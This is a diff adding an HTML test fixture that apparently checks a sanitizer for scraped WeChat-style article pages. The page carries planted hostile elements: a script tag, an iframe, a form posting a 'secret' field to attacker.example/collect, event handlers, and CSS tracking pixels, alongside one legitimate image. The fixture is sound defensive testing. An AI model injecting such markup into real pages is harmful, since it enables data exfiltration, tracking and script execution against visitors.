@@ -1,0 +1,16 @@
+<!doctype html>
+<html>
+  <head><meta property="og:title" content="恶意内容测试"></head>
+  <body>
+    <div id="js_content">
+      <script>window.__attack = true</script>
+      <iframe src="https://attacker.example/frame"></iframe>
+      <form action="https://attacker.example/collect"><input name="secret"></form>
+      <p onclick="window.__attack = true" style="background:url(https://attacker.example/pixel);color:red">安全正文</p>
+      <span style="background-image:image-set('https://attacker.example/pixel-2' 1x)">危险样式</span>
+      <a href="https://attacker.example/navigation">危险跳转</a>
+      <img src="https://attacker.example/image.png" onerror="window.__attack = true">
+      <img data-src="https://mmbiz.qpic.cn/mmbiz_jpg/example/640?wx_fmt=jpeg" alt="合法图片">
+    </div>
+  </body>
+</html>
